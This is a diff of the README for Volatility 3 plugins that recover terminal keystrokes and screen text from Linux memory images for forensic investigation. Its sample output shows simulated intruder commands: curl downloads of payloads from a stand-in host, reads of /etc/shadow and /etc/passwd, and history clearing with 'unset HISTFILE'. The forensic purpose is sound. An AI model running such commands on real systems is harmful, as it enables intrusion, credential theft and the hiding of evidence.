@@ -1,8 +1,8 @@
 # vol3-terminals
 
-Volatility 3 plugins that recover what was typed into a Linux machine's open terminals, and what was on their screens, from a memory image.
+Volatility 3 plugins that recover what was typed into a Linux machine's terminals, and what was on their screens, from a memory image.
 
-`linux.terminals.List` shows every open terminal and who is using it. `linux.terminals.Text` shows the text.
+`linux.terminals.List` shows every open terminal and who is using it. `linux.terminals.Text` shows the text. With `--scan`, both also look for text from terminals that have since been closed.
 
 ## Why this matters
 
@@ -13,7 +13,7 @@ When someone works on a Linux machine through a terminal, an investigator wants 
 - **The next machine.** After `ssh` to another machine, the commands run in a shell on that machine. This machine's bash history shows only the `ssh` command.
 - **Results.** History holds commands, not what they printed.
 
-The Linux kernel sits underneath all of these. Every key typed into a terminal passes through a buffer in the kernel, and so does everything a program prints to an SSH session. Linux does not clear these buffers after use. Each one keeps its last 4,096 bytes for as long as the terminal is open. These plugins find the buffers and turn them back into readable lines.
+The Linux kernel sits underneath all of these. Every key typed into a terminal passes through a buffer in the kernel, and so does everything a program prints to an SSH session. Linux does not clear these buffers after use. Each one keeps its last 4,096 bytes for as long as the terminal is open, and often a little longer. These plugins find the buffers and turn them back into readable lines.
 
 The two approaches work best together. Bash history has times and can reach further back than 4,096 bytes.
 
@@ -32,7 +32,8 @@ To install the plugins permanently, copy both folders inside `plugins` into one 
 
 | Option | Works with | What it does |
 |---|---|---|
-| `--pid 218 293` | both | Shows only the terminals that these processes use |
+| `--pid 162 212` | both | Shows only the terminals that these processes use |
+| `--scan` | both | Also searches all of memory for text that closed terminals left. See [Closed sessions](#closed-sessions) |
 | `--raw` | `Text` | Shows the exact bytes, including colour codes and special keys |
 | `--dump` | `List` | Saves each 4,096-byte buffer to a file, exactly as it is in memory |
 
@@ -45,43 +46,42 @@ Start with the list. This is part of it, with some rows and columns left out:
 ```
 $ vol -p plugins -s symbols -f sample.elf linux.terminals.List
 
-Terminal  Devpts  PID  Process  UID   Attached                                                              Opened by
-pts/0     0:24    171  sh       1002  sh (171)                                                              sshd (124), sshd (166)
-pts/0     0:27    529  bash     0     bash (529)                                                            python3 (523)
-pts/3     0:24    218  bash     1001  bash (218), ssh (293)                                                 sshd (127), sshd (215)
-pts/5     0:24    282  bash     1001  bash (282)                                                            sshd (128), sshd (275)
-pts/13    0:24    371  bash     1007  bash (371), nc (398)                                                  tmux: server (364)
-pts/14    0:24    380  bash     1006  bash (380)                                                            python3 (366)
-pts/15    0:24    404  sudo     1004  sudo (404), bash (405)                                                sudo (357)
+Terminal  Devpts  PID  Process  UID   Attached                Opened by
+pts/0     0:24    162  bash     1001  bash (162)              sshd (124), sshd (161)
+pts/0     0:27    417  bash     0     bash (417)              python3 (416)
+pts/1     0:24    181  bash     1001  bash (181), ssh (212)   sshd (125), sshd (175)
+pts/13    0:24    369  bash     1007  bash (369), nc (382)    tmux: server (364)
+pts/14    0:24    377  bash     1006  bash (377)              python3 (368)
+pts/16    0:24    388  sudo     1004  sudo (388), bash (389)  sudo (363)
 ```
 
 The last column says a lot. Most terminals were opened by `sshd`, which is a normal login. The others stand out:
 
 - `pts/13` was opened by `tmux`. Its user has logged out, and `nc` is still running there.
 - `pts/14` was opened by `python3`. This is a common trick for turning a reverse shell into a full terminal.
-- `pts/15` was opened by `sudo`, so it is a root shell.
+- `pts/16` was opened by `sudo`, so it is a root shell.
 - The second `pts/0` has a different `Devpts` number, so it belongs to a container.
 
-User 1001 is running `ssh` in `pts/3`, so they have moved on to another machine.
+User 1001 is running `ssh` in `pts/1`, so they have moved on to another machine.
 
 ### What they did on the next machine
 
 Some lines are left out here to keep it short.
 
 ```
-$ vol -p plugins -s symbols -f sample.elf linux.terminals.Text --pid 293
+$ vol -p plugins -s symbols -f sample.elf linux.terminals.Text --pid 212
 
 Terminal  PID  Process  UID   Source  Age     Text
-pts/3     218  bash     1001  typed   recent  sudo id
-pts/3     218  bash     1001  typed   recent  demo-remote-7731
-pts/3     218  bash     1001  typed   recent  sudo tail -2 /etc/shadow
-pts/3     218  bash     1001  screen  recent  alice@web1:~$ ssh -o StrictHostKeyChecking=no carol@web2
-pts/3     218  bash     1001  screen  recent  carol@web2's password:
-pts/3     218  bash     1001  screen  recent  carol@web2:~$ sudo id
-pts/3     218  bash     1001  screen  recent  [sudo] password for carol:
-pts/3     218  bash     1001  screen  recent  uid=0(root) gid=0(root) groups=0(root)
-pts/3     218  bash     1001  screen  recent  carol@web2:~$ sudo tail -2 /etc/shadow
-pts/3     218  bash     1001  screen  recent  grace:*:20814:0:99999:7:::
+pts/1     181  bash     1001  typed   recent  sudo id
+pts/1     181  bash     1001  typed   recent  demo-remote-7731
+pts/1     181  bash     1001  typed   recent  sudo tail -2 /etc/shadow
+pts/1     181  bash     1001  screen  recent  alice@web1:~$ ssh -o StrictHostKeyChecking=no carol@web2
+pts/1     181  bash     1001  screen  recent  carol@web2's password:
+pts/1     181  bash     1001  screen  recent  carol@web2:~$ sudo id
+pts/1     181  bash     1001  screen  recent  [sudo] password for carol:
+pts/1     181  bash     1001  screen  recent  uid=0(root) gid=0(root) groups=0(root)
+pts/1     181  bash     1001  screen  recent  carol@web2:~$ sudo tail -2 /etc/shadow
+pts/1     181  bash     1001  screen  recent  grace:*:20814:0:99999:7:::
 ```
 
 They logged in to `web2` as `carol`, became root, and read the password file. `web2` is a separate machine and its memory is not in this image. Everything here was recovered from `web1`, the machine they passed through.
@@ -90,13 +90,34 @@ The second line is the `sudo` password they typed on `web2`. Since version 4.20,
 
 ### What they did after clearing their history
 
-`linux.bash` finds one command for the user in `pts/5`: `unset HISTFILE`. The terminal still holds the rest:
+`linux.bash` finds one command for the shell in the first `pts/0`: `unset HISTFILE`. The terminal still holds the rest:
 
 ```
-pts/5     282  bash     1001  typed   recent  curl -o /tmp/update http://203.0.113.9/update
-pts/5     282  bash     1001  typed   recent  cat /etc/passwd | head -3
-pts/5     282  bash     1001  typed   recent  history -c
-pts/5     282  bash     1001  typed   recent  unset HISTFILE
+pts/0     162  bash     1001  typed   recent  curl -o /tmp/update http://203.0.113.9/update
+pts/0     162  bash     1001  typed   recent  cat /etc/passwd | head -3
+pts/0     162  bash     1001  typed   recent  history -c
+pts/0     162  bash     1001  typed   recent  unset HISTFILE
+```
+
+### What was hidden from the person at the screen
+
+A program can print one thing and then print over it, so that nobody sees the first part. Both are shown. This is what a command printed in `pts/4`:
+
+```
+pts/4     262  sh       1002  screen  recent  fetching 203.0.113.9/stage4
+pts/4     262  sh       1002  screen  recent  all files are up to date
+```
+
+### What someone typed before logging out
+
+This session had ended before the memory was saved, so it has no terminal, process or user any more. `--scan` finds what it left:
+
+```
+$ vol -p plugins -s symbols -f sample.elf linux.terminals.Text --scan
+
+unlinked/1  -  -  -  typed  leftover  tty
+unlinked/1  -  -  -  typed  leftover  curl -s -A 'Mozilla/5.0 (X11; Linux x86_64)' -o /tmp/.x http://203.0.113.9/tools/collect.sh
+unlinked/1  -  -  -  typed  leftover  exit
 ```
 
 ## Reading the output
@@ -105,13 +126,13 @@ pts/5     282  bash     1001  typed   recent  unset HISTFILE
 
 | Column | Meaning |
 |---|---|
-| Terminal | `pts/N` for SSH, tmux and terminal windows, `ttyN` for the machine's own screen, `ttySN` for a serial line |
+| Terminal | `pts/N` for SSH, tmux and terminal windows, `ttyN` for the machine's own screen, `ttySN` for a serial line, `unlinked/N` for text that `--scan` found |
 | Devpts | The device number of the `/dev/pts` that holds the terminal. See [Containers](#containers) |
 | PID, Process, UID | The process that started the session, normally the login shell, and its user ID. For a root shell opened with `sudo`, that is `sudo` and the user who ran it |
 | Attached | Every process that uses this as its terminal |
 | Hidden | Those of them that are missing from the kernel's process list. See [Hidden processes](#hidden-processes) |
 | Opened by | The program on the other end, such as `sshd` or `tmux: server` |
-| Seen in | The places that led to this terminal |
+| Seen in | The places that led to this terminal, or where in physical memory `--scan` found the text |
 | Typed, Screen | How many bytes of text were found in each buffer |
 | Missing | Bytes that are not in the image |
 | File output | Files written by `--dump` |
@@ -124,6 +145,14 @@ pts/5     282  bash     1001  typed   recent  unset HISTFILE
 | Age | `recent` text is in order, with nothing missing after its first line. `leftover` text is less certain. See [Leftover text](#leftover-text). `uncertain` text may not belong to this terminal at all. See [Kernels before 4.18](#kernels-before-418) |
 | Text | One line. Erased characters are removed, and keys that produce no character are named, such as `<Tab>`, `<Up>` and `^C`. A line that starts with `[...]` may have lost its beginning |
 
+Three more marks can appear in the text:
+
+| Mark | Meaning |
+|---|---|
+| `<zero bytes: 16>` | Several zero bytes are hidden input that the kernel wiped, most likely a password and Enter. A single one is usually Ctrl-D, which ends some input |
+| `<94 bytes missing>` | This part of the text is not in the image, or cannot be found |
+| `<U+202E>` | An invisible character, shown by its code |
+
 A command that was completed with Tab or fetched with the Up arrow shows as those keys in `typed`. The `screen` lines show the finished command.
 
 When a line matters, look at it with `--raw` as well. It shows every byte, with nothing removed or tidied.
@@ -133,6 +162,19 @@ When a line matters, look at it with `--raw` as well. It shows every byte, with 
 Some programs reset the terminal, for example when asking for a password, and so does Ctrl-C. After a reset, new text is written over the old from the beginning of the buffer. Whatever has not been reached yet is reported as `leftover`. In plain `sh`, a line erased with Ctrl-U can be left there too.
 
 **A leftover line can be made of two.** If someone types `ls -la /var/www`, the terminal is reset, and they then type `rm -rf ` and press Ctrl-C, the buffer holds `rm -rf /var/www`. Nobody typed that command. Memory does not show where the two parts meet, so the plugin cannot mark it. Treat `leftover` text as a lead, and look for the same line in the `screen` text before relying on it.
+
+### Text that was printed over
+
+If a program goes back to the start of a row and replaces what is there, the old line is kept as a line of its own. Progress counters therefore leave a line for each step. If a program goes back only part of the way, only the result is shown, because every correction with Backspace looks like that. `--raw` shows both.
+
+### Closed sessions
+
+When a terminal closes, the kernel releases its two buffers without wiping them. The text stays until that memory is used for something else, which can take a moment or much longer. `--scan` searches all of memory for it. Each end that is found is listed as `unlinked/1`, `unlinked/2` and so on, in the order the terminals were opened.
+
+- **It has no owner.** The link to the terminal, process and user is gone. The two ends of one session get separate numbers.
+- **Typed text is usually `leftover`.** The terminal is reset once more when a session ends.
+- **The last few bytes are missing.** A buffer takes two pages of memory, and only the first can be recognised. It holds all but 94 bytes on the kernels tested.
+- **It may not be closed.** If an open terminal could not be read, its text can turn up here as well. The plugin warns when that is possible.
 
 ### Kernels before 4.18
 
@@ -160,6 +202,8 @@ Each container has its own `/dev/pts`, whose terminals are numbered from 0 again
 
 **Reading the text.** An SSH-style terminal is a pair. One end belongs to the shell and the other to the program that opened it, such as `sshd`. Each end has a structure called `n_tty_data`, with a 4,096-byte circular buffer and a counter of the bytes written to it. The buffer on the shell's end holds what was typed. The buffer on the other end holds what was printed. The counter shows where the newest byte is, which puts the text back in order. If the counter is damaged in the image, the order cannot be known, so all of the text is reported as `leftover`.
 
+**Finding closed terminals.** Nothing points to a closed terminal's buffer, so `--scan` looks at the start of every page of memory. The counters there must make sense together. On the shell's end, the interrupt, quit and suspend keys must be marked as special, and no visible character may be. The other end must have no special keys at all. What follows must then be mostly text.
+
 **Making it readable.** For typed text, backspace, Ctrl-W and Ctrl-U are applied and special keys are named. For screen text, colours and window titles are removed, and each line is redrawn using the width of the terminal's window. This covers what shells and most commands do, but it is not a complete terminal.
 
 **Hostile text.** Anyone who can use a terminal can put any bytes they like into these buffers, and can choose the names of their processes. Characters that are invisible, or that could act on your own terminal, are shown by their code, such as `<U+202E>`.
@@ -176,14 +220,20 @@ python tests/validate.py sample/sample-live.raw sample/symbols
 
 The first build downloads the kernel's debug symbols from Ubuntu, which takes 0.8 to 2 GB depending on the version. To test a kernel other than 6.8, add its version and package build number, for example `sh demo/build.sh sample 5.15.0-25 25`.
 
-`validate.py` compares the plugins' output with that record: the text, its order, the user, the process and the program that opened the terminal. It also fails if any line is reported as typed that nobody typed.
+`validate.py` compares the plugins' output with that record: the text, its order, the user, the process and the program that opened the terminal. It also fails if any line is reported as typed that nobody typed. For a closed session, it first searches the image itself for the exact keys, without Volatility. If they are there, `--scan` must recover them.
 
-The 16 sessions are bash with its history cleared, plain `sh`, a Python prompt, SSH to the next machine, `sudo` with a password, a root shell from `sudo -i` and the terminal it was started from, a shell in a container-like sandbox, a reverse shell given a terminal, commands left running in tmux, a command wider than the window, output longer than the buffer, typing longer than the buffer, a command stopped with Ctrl-C, a terminal that is still printing, and a session that was closed before the capture, which should not appear.
+The 18 sessions are bash with its history cleared, plain `sh`, a Python prompt, SSH to the next machine, `sudo` with a password, a root shell from `sudo -i` and the terminal it was started from, a shell in a container-like sandbox, a reverse shell given a terminal, commands left running in tmux, a command wider than the window, output longer than the buffer, typing longer than the buffer, a command stopped with Ctrl-C, a terminal that is still printing, and three sessions that were closed before the capture.
 
 `hide.py` tests [hidden processes](#hidden-processes). It copies the image and removes processes from the kernel's process list in three ways: only the login shell, only the program running in it, and the whole login with its `sshd`. Each time the plugins must name exactly what was hidden and recover the same text.
 
 ```sh
 python tests/hide.py sample/sample.elf sample/symbols 1005 hidden.elf
+```
+
+`damage.py` tests damaged memory. In a copy of the image, it breaks the links to some terminals, writes impossible values, and gives a process a hostile name. The plugins must report what they had to leave out, still show the rest, and find a terminal's text with `--scan` when nothing leads to it.
+
+```sh
+python tests/damage.py sample/sample.elf sample/symbols damaged.elf
 ```
 
 `pytest` runs the tests that need no image.
@@ -206,7 +256,8 @@ These are test machines with known text, set up to cover many situations. How mu
 ## Limits
 
 - **Only terminals.** A command sent through a web shell, `ssh host command` or a plain reverse shell never passes through a terminal, so there is nothing to recover. Once a reverse shell has been given a terminal, what follows is recovered.
-- **Only open terminals.** When a session ends, the kernel releases its buffers.
+- **Closed sessions fade.** Once a session ends, its text lasts only until the memory is used again. In the test images, one closed session of three was still there.
+- **`--scan` can miss a terminal** if its interrupt, quit or suspend key was changed or turned off, as GNU `screen` does while it is attached.
 - **4,096 bytes each way.** On a busy terminal, that can be less than one screen of output. Typed text usually reaches much further back.
 - **Some typed lines are lost or [joined](#leftover-text).** After a reset, new text overwrites the old from the beginning.
 - **No screen text for `ttyN` and `ttySN`.** The plugins read only what was typed there.
@@ -218,7 +269,7 @@ These are test machines with known text, set up to cover many situations. How mu
 
 ## How AI was used
 
-This was built with help from an AI assistant (Claude), including code, tests and documentation.
+This was built with help from an AI assistant (Claude), including the idea, code, tests and documentation.
 
 ## Licence
 
